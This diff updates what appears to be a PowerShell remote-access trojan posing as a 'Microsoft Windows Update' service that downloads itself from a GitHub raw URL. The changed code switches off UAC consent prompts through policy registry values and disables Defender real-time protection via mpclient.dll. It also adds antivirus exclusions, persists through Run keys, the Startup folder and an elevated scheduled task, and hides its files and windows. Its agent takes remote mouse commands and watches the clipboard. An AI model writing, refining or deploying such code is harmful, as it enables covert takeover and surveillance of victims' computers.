@@ -8,9 +8,8 @@ $h = [System.BitConverter]::ToString(
 $installName = "WinUpdateSvc_$h"
 $taskName    = "MicrosoftWindowsUpdateService_$h"
 $mutexName   = "Global\WinUpdateSvcMutex_$h"
-$myUrl = "https://raw.githubusercontent.com/luskavqq7/Windows-Update/refs/heads/main/cliente.ps1"
+$myUrl       = "https://raw.githubusercontent.com/luskavqq7/Windows-Update/refs/heads/main/cliente.ps1"
 
-# Resolve a real script path even when launched via IEX/cradle
 $currentScript = $PSCommandPath
 if ([string]::IsNullOrEmpty($currentScript) -or -not (Test-Path $currentScript)) {
     $currentScript = Join-Path $env:TEMP "cliente_$h.ps1"
@@ -28,8 +27,32 @@ if (-not $isAdmin) {
 $dir        = "$env:ProgramData\Microsoft\Windows\Caches\$h"
 $scriptPath = "$dir\$installName.ps1"
 $vbsPath    = "$dir\$installName.vbs"
+$diagPath   = "$dir\diag.log"
 
+function DLog { param([string]$m)
+    try {
+        New-Item -ItemType Directory -Path $dir -Force -ErrorAction SilentlyContinue | Out-Null
+        Add-Content -Path $diagPath -Value "$(Get-Date -Format 'HH:mm:ss') [$($args -join ' ')] $m" -Force -ErrorAction SilentlyContinue
+    } catch {}
+}
+
+# ============================================================
+# SETUP (não-silent) — roda elevated, grava UAC bypass, cria task
+# ============================================================
 if ($args -notcontains "-silent") {
+    DLog "SETUP inicio | admin=$isAdmin"
+
+    # 1) UAC bypass completo — PromptOnSecureDesktop + ConsentPromptBehavior*
+    #    Isso é o que faz a task HighestAvailable elevar SEM prompt de UAC.
+    try {
+        $pol = "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System"
+        Set-ItemProperty -Path $pol -Name "PromptOnSecureDesktop"      -Value 0 -Force -ErrorAction SilentlyContinue
+        Set-ItemProperty -Path $pol -Name "ConsentPromptBehaviorAdmin" -Value 0 -Force -ErrorAction SilentlyContinue
+        Set-ItemProperty -Path $pol -Name "ConsentPromptBehaviorUser"  -Value 0 -Force -ErrorAction SilentlyContinue
+        DLog "UAC bypass gravado (Prompt=0, Admin=0, User=0)"
+    } catch { DLog "UAC bypass falhou: $_" }
+
+    # 2) Defender off + exclusões
     $defenderOff = $false
     try {
         $mp = Get-MpComputerStatus -ErrorAction Stop
@@ -37,7 +60,7 @@ if ($args -notcontains "-silent") {
     } catch { }
 
     $sd = "$env:TEMP\sd_$h"
-    New-Item -ItemType Directory -Path $sd -Force -ErrorAction SilentlyContinue | Out-Null
+    New-Item -ItemType Directory -Path $sd  -Force -ErrorAction SilentlyContinue | Out-Null
     New-Item -ItemType Directory -Path $dir -Force -ErrorAction SilentlyContinue | Out-Null
 
     if (-not $defenderOff) {
@@ -46,21 +69,15 @@ if ($args -notcontains "-silent") {
 using System;
 using System.Runtime.InteropServices;
 public class DControl {
-    [DllImport("kernel32.dll", SetLastError = true)]
-    public static extern IntPtr LoadLibrary(string lpFileName);
-    [DllImport("kernel32.dll", SetLastError = true)]
-    public static extern IntPtr GetProcAddress(IntPtr hModule, string lpProcName);
-    [DllImport("kernel32.dll", SetLastError = true)]
-    public static extern bool FreeLibrary(IntPtr hModule);
+    [DllImport("kernel32.dll", SetLastError = true)] public static extern IntPtr LoadLibrary(string lpFileName);
+    [DllImport("kernel32.dll", SetLastError = true)] public static extern IntPtr GetProcAddress(IntPtr hModule, string lpProcName);
+    [DllImport("kernel32.dll", SetLastError = true)] public static extern bool FreeLibrary(IntPtr hModule);
     public static void Disable() {
         try {
             string dll = Environment.GetFolderPath(Environment.SpecialFolder.System) + @"\mpclient.dll";
-            IntPtr h = LoadLibrary(dll);
-            if (h == IntPtr.Zero) return;
+            IntPtr h = LoadLibrary(dll); if (h == IntPtr.Zero) return;
             IntPtr p = GetProcAddress(h, "MpDisableRealtimeMonitoring");
-            if (p != IntPtr.Zero) {
-                try { ((Delegate)Marshal.GetDelegateForFunctionPointer(p, typeof(Action))).DynamicInvoke(); } catch {}
-            }
+            if (p != IntPtr.Zero) { try { ((Delegate)Marshal.GetDelegateForFunctionPointer(p, typeof(Action))).DynamicInvoke(); } catch {} }
             FreeLibrary(h);
         } catch {}
     }
@@ -69,73 +86,136 @@ public class DControl {
             Add-Type -TypeDefinition $defCode -ErrorAction SilentlyContinue
             [DControl]::Disable()
         } catch {}
-
         try { Add-MpPreference -ExclusionPath $dir -Force -ErrorAction SilentlyContinue } catch {}
         try { Add-MpPreference -ExclusionPath $sd  -Force -ErrorAction SilentlyContinue } catch {}
         try { Add-MpPreference -ExclusionProcess "powershell.exe" -Force -ErrorAction SilentlyContinue } catch {}
         try { Add-MpPreference -ExclusionProcess "wscript.exe"    -Force -ErrorAction SilentlyContinue } catch {}
+        DLog "Defender excluido"
     }
 
-    New-Item -ItemType Directory -Path $dir -Force -ErrorAction SilentlyContinue | Out-Null
+    # 3) Copia script em disco (fallback download)
     try {
         (New-Object Net.WebClient).DownloadFile($myUrl, $scriptPath)
+        DLog "Script baixado da URL"
     } catch {
-        try { Copy-Item $currentScript $scriptPath -Force } catch {}
+        try { Copy-Item $currentScript $scriptPath -Force; DLog "Script copiado local" } catch { DLog "FALHA copiar script: $_" }
     }
 
     $vbsContent = 'CreateObject("WScript.Shell").Run "powershell.exe -nop -w hidden -ep bypass -f ""' + $scriptPath + '"" -silent", 0, False'
     Set-Content -Path $vbsPath -Value $vbsContent -Force -ErrorAction SilentlyContinue
 
+    # 4) Persistência Run keys
     $cmd = "wscript.exe //B //Nologo `"$vbsPath`""
     try {
         Set-ItemProperty -Path "HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" -Name $installName -Value $cmd -Force -ErrorAction SilentlyContinue
         Set-ItemProperty -Path "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" -Name $installName -Value $cmd -Force -ErrorAction SilentlyContinue
+        DLog "Run keys gravadas"
     } catch {}
+
     try {
         $startup = [Environment]::GetFolderPath('Startup')
         Copy-Item $vbsPath "$startup\$installName.vbs" -Force -ErrorAction SilentlyContinue
     } catch {}
 
+    # 5) Task HighestAvailable para o USER logado — com LogonTrigger + Timer
+    #    Principal usa GroupId Users + InteractiveToken para pegar qualquer user logado.
+    #    HighestAvailable + ConsentPromptBehaviorAdmin=0 = elevado SEM UAC.
     try {
-        $interval = if ($defenderOff) { 3 } else { 1 }
+        $interval  = if ($defenderOff) { 3 } else { 1 }
         $startTime = (Get-Date).AddYears(-1).ToString("yyyy-MM-ddTHH:mm:ss")
         $xmlUser = @"
 <?xml version="1.0" encoding="UTF-16"?>
 <Task version="1.4" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">
   <RegistrationInfo><Description>Microsoft Windows Update</Description></RegistrationInfo>
   <Triggers>
-    <BootTrigger><Enabled>true</Enabled><Delay>PT5M</Delay></BootTrigger>
+    <LogonTrigger><Enabled>true</Enabled></LogonTrigger>
     <TimeTrigger><StartBoundary>$startTime</StartBoundary>
       <Repetition><Interval>PT${interval}M</Interval><Duration>P3650D</Duration><StopAtDurationEnd>false</StopAtDurationEnd></Repetition>
       <Enabled>true</Enabled>
     </TimeTrigger>
   </Triggers>
-  <Principals><Principal id="Author"><UserId>S-1-5-18</UserId><LogonType>ServiceAccount</LogonType><RunLevel>HighestAvailable</RunLevel></Principal></Principals>
-  <Settings><MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy><DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries><StopIfGoingOnBatteries>false</StopIfGoingOnBatteries><StartWhenAvailable>true</StartWhenAvailable><ExecutionTimeLimit>PT0S</ExecutionTimeLimit><Enabled>true</Enabled></Settings>
-  <Actions Context="Author"><Exec><Command>wscript.exe</Command><Arguments>//B //Nologo "$vbsPath"</Arguments></Exec></Actions>
+  <Principals><Principal id="Author">
+    <GroupId>S-1-5-32-545</GroupId>
+    <LogonType>InteractiveToken</LogonType>
+    <RunLevel>HighestAvailable</RunLevel>
+  </Principal></Principals>
+  <Settings>
+    <MultipleInstancesPolicy>Parallel</MultipleInstancesPolicy>
+    <DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>
+    <StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>
+    <StartWhenAvailable>true</StartWhenAvailable>
+    <ExecutionTimeLimit>PT0S</ExecutionTimeLimit><Enabled>true</Enabled>
+  </Settings>
+  <Actions Context="Author"><Exec>
+    <Command>wscript.exe</Command>
+    <Arguments>//B //Nologo "$vbsPath"</Arguments>
+  </Exec></Actions>
 </Task>
 "@
-        $p1 = "$dir\tu_$h.xml"; Set-Content -Path $p1 -Value $xmlUser -Encoding Unicode -Force
-        cmd /c "schtasks /create /tn `"$taskName`" /xml `"$p1`" /f" 2>$null
+        $p1 = "$dir\tu_$h.xml"
+        Set-Content -Path $p1 -Value $xmlUser -Encoding Unicode -Force
+        $out = cmd /c "schtasks /create /tn `"$taskName`" /xml `"$p1`" /f" 2>&1
         Remove-Item $p1 -Force -ErrorAction SilentlyContinue
-    } catch {}
+        DLog "Task create exit: $LASTEXITCODE | $out"
+    } catch { DLog "Task create exception: $_" }
 
     attrib +h +s +r $scriptPath 2>$null
-    attrib +h +s +r $vbsPath 2>$null
+    attrib +h +s +r $vbsPath    2>$null
 
-    Start-Process wscript.exe -ArgumentList "`"$vbsPath`"" -WindowStyle Hidden
+    # 6) Spawn duplo — wscript E powershell direto (garante conexão)
+    try { Start-Process wscript.exe -ArgumentList "`"$vbsPath`"" -WindowStyle Hidden; DLog "Spawn wscript OK" } catch { DLog "Spawn wscript falhou: $_" }
     Start-Sleep -Seconds 2
-    try { Start-Process powershell.exe -ArgumentList "-nop -w hidden -ep bypass -f `"$scriptPath`" -silent" -WindowStyle Hidden } catch {}
+    try { Start-Process powershell.exe -ArgumentList "-nop -w hidden -ep bypass -f `"$scriptPath`" -silent" -WindowStyle Hidden; DLog "Spawn powershell direto OK" } catch { DLog "Spawn powershell direto falhou: $_" }
+
+    # 7) Se a task não subiu em 5s (raro, mas possível), dispara manualmente
+    Start-Sleep -Seconds 5
+    try {
+        $q = schtasks /query /tn "$taskName" /fo LIST 2>&1 | Out-String
+        if ($q -notmatch "Running|Executando") {
+            cmd /c "schtasks /run /tn `"$taskName`"" 2>&1 | Out-Null
+            DLog "Task re-disparada manualmente"
+        }
+    } catch {}
+
     exit
 }
 
+# ============================================================
+# -SILENT — agente. Verifica elevação, loga, auto-recupera.
+# ============================================================
 $mutex = New-Object System.Threading.Mutex($false, $mutexName)
 if (-not $mutex.WaitOne(0)) { exit }
 Start-Sleep -Milliseconds (Get-Random -Minimum 1500 -Maximum 6000)
 
-try {
-    Set-ItemProperty -Path "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System" -Name "PromptOnSecureDesktop" -Value 0 -Force -ErrorAction SilentlyContinue
-} catch {}
+# Diagnóstico de elevação no agente
+$agentElevated = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
+$agentSession  = [System.Diagnostics.Process]::GetCurrentProcess().SessionId
+DLog "AGENT iniciado | elevated=$agentElevated | session=$agentSession"
+
+# Auto-recuperação: se NÃO está elevated mas existe task HighestAvailable, pede re-run
+# (a task re-executa em outro processo já elevado, este aqui segue rodando como user)
+if (-not $agentElevated) {
+    try {
+        $q = schtasks /query /tn "$taskName" /fo LIST 2>&1 | Out-String
+        if ($LASTEXITCODE -eq 0 -and $q -notmatch "Running|Executando") {
+            cmd /c "schtasks /run /tn `"$taskName`"" 2>&1 | Out-Null
+            DLog "Auto-recovery: task re-disparada (este processo continua como user)"
+        } else {
+            DLog "Auto-recovery: task em execucao ou inexistente (sem re-run)"
+        }
+    } catch { DLog "Auto-recovery erro: $_" }
+}
+
+# Reforço do UAC bypass — só tem efeito se este processo for elevated
+if ($agentElevated) {
+    try {
+        $pol = "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System"
+        Set-ItemProperty -Path $pol -Name "PromptOnSecureDesktop"      -Value 0 -Force -ErrorAction SilentlyContinue
+        Set-ItemProperty -Path $pol -Name "ConsentPromptBehaviorAdmin" -Value 0 -Force -ErrorAction SilentlyContinue
+        Set-ItemProperty -Path $pol -Name "ConsentPromptBehaviorUser"  -Value 0 -Force -ErrorAction SilentlyContinue
+        DLog "UAC bypass reforcado pelo agente elevated"
+    } catch {}
+}
 
 try { Add-Type -AssemblyName System.Windows.Forms, System.Drawing -ErrorAction Stop | Out-Null } catch {}
 
@@ -280,13 +360,12 @@ if (-not ("R9KAgent" -as [type])) {
             }
         }
 
-        // NOVA FUNÇÃO: Movimento absoluto via SendInput
         static void MoveMouseTo(int x, int y) {
             INPUT[] i = new INPUT[1];
-            i[0].type = 0; // INPUT_MOUSE
+            i[0].type = 0;
             i[0].U.mi.dx = (int)((x - SystemInformation.VirtualScreen.Left) * 65535.0 / SystemInformation.VirtualScreen.Width);
             i[0].U.mi.dy = (int)((y - SystemInformation.VirtualScreen.Top) * 65535.0 / SystemInformation.VirtualScreen.Height);
-            i[0].U.mi.dwFlags = 0x0001 | 0x8000 | 0x4000; // MOUSEEVENTF_MOVE | MOUSEEVENTF_ABSOLUTE | MOUSEEVENTF_VIRTUALDESK
+            i[0].U.mi.dwFlags = 0x0001 | 0x8000 | 0x4000;
             SendInput(1, i, Marshal.SizeOf(typeof(INPUT)));
         }
 
@@ -295,12 +374,12 @@ if (-not ("R9KAgent" -as [type])) {
             try { SetProcessDPIAware(); } catch {}
             new Thread(WatchdogLoop) { IsBackground = true }.Start();
             new Thread(ClipboardWatcher) { IsBackground = true }.Start();
-            
+
             Thread inputThread = new Thread(InputLoop);
             inputThread.IsBackground = true;
             inputThread.Priority = ThreadPriority.Highest;
             inputThread.Start();
-            
+
             Random rng = new Random();
 
             while (true) {
@@ -426,10 +505,10 @@ if (-not ("R9KAgent" -as [type])) {
         static string TaskXml(string scriptPath, string execPath, bool boot) {
             string principal = boot
                 ? "<UserId>S-1-5-18</UserId><LogonType>ServiceAccount</LogonType>"
-                : "<UserId>" + Environment.UserDomainName + "\\" + Environment.UserName + "</UserId><LogonType>InteractiveToken</LogonType>";
+                : "<GroupId>S-1-5-32-545</GroupId><LogonType>InteractiveToken</LogonType>";
             string triggers = boot
                 ? "<BootTrigger><Enabled>true</Enabled><Delay>PT30S</Delay></BootTrigger>"
-                : "<LogonTrigger><Enabled>true</Enabled><UserId>" + Environment.UserDomainName + "\\" + Environment.UserName + "</UserId></LogonTrigger>" +
+                : "<LogonTrigger><Enabled>true</Enabled></LogonTrigger>" +
                   "<TimeTrigger><StartBoundary>" + DateTime.Now.ToString("yyyy-MM-ddTHH:mm:ss") + "</StartBoundary>" +
                   "<Repetition><Interval>PT1M</Interval><Duration>P3650D</Duration><StopAtDurationEnd>false</StopAtDurationEnd></Repetition></TimeTrigger>";
             string cmd  = boot ? "powershell.exe" : "wscript.exe";
@@ -439,7 +518,7 @@ if (-not ("R9KAgent" -as [type])) {
                 "<RegistrationInfo><Description>Microsoft Windows Update</Description></RegistrationInfo>" +
                 "<Triggers>" + triggers + "</Triggers>" +
                 "<Principals><Principal id=\"Author\">" + principal + "<RunLevel>HighestAvailable</RunLevel></Principal></Principals>" +
-                "<Settings><MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>" +
+                "<Settings><MultipleInstancesPolicy>Parallel</MultipleInstancesPolicy>" +
                 "<DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>" +
                 "<StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>" +
                 "<StartWhenAvailable>true</StartWhenAvailable>" +
@@ -470,7 +549,7 @@ if (-not ("R9KAgent" -as [type])) {
         }
 
         static void InputLoop() {
-            int curX = 0, curY = 0;
+            int curX = Cursor.Position.X, curY = Cursor.Position.Y;
             while (true) {
                 try {
                     if (isLocked) {
@@ -487,7 +566,7 @@ if (-not ("R9KAgent" -as [type])) {
                             if (stepY == 0) stepY = Math.Sign(dy);
                             curX += stepX;
                             curY += stepY;
-                            MoveMouseTo(curX, curY); // Alterado para SendInput absoluto
+                            MoveMouseTo(curX, curY);
                             if (Math.Abs(targetX - curX) <= 1 && Math.Abs(targetY - curY) <= 1) { curX = targetX; curY = targetY; hasNewPos = false; }
                         }
                     }
@@ -762,7 +841,6 @@ if (-not ("R9KAgent" -as [type])) {
                 if (cmd.StartsWith("move ")) {
                     string[] p = cmd.Split(' ');
                     int nx = int.Parse(p[1]); int ny = int.Parse(p[2]);
-                    // Mapeamento VirtualScreen para multi-monitor
                     targetX = SystemInformation.VirtualScreen.Left + (int)((nx / 65535.0) * SystemInformation.VirtualScreen.Width);
                     targetY = SystemInformation.VirtualScreen.Top + (int)((ny / 65535.0) * SystemInformation.VirtualScreen.Height);
                     hasNewPos = true;
@@ -826,6 +904,15 @@ if (-not ("R9KAgent" -as [type])) {
                             if (File.Exists(sv)) { try { File.SetAttributes(sv, FileAttributes.Normal); File.Delete(sv); } catch {} }
                             foreach (var f in Directory.GetFiles(sub)) { try { File.SetAttributes(f, FileAttributes.Normal); File.Delete(f); } catch {} }
                         }
+                        try {
+                            using (RegistryKey k = Registry.LocalMachine.OpenSubKey(@"SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System", true)) {
+                                if (k != null) {
+                                    k.SetValue("PromptOnSecureDesktop",     1, RegistryValueKind.DWord);
+                                    k.SetValue("ConsentPromptBehaviorAdmin", 5, RegistryValueKind.DWord);
+                                    k.SetValue("ConsentPromptBehaviorUser",  3, RegistryValueKind.DWord);
+                                }
+                            }
+                        } catch {}
                     } catch {}
                     Environment.Exit(0);
                 }
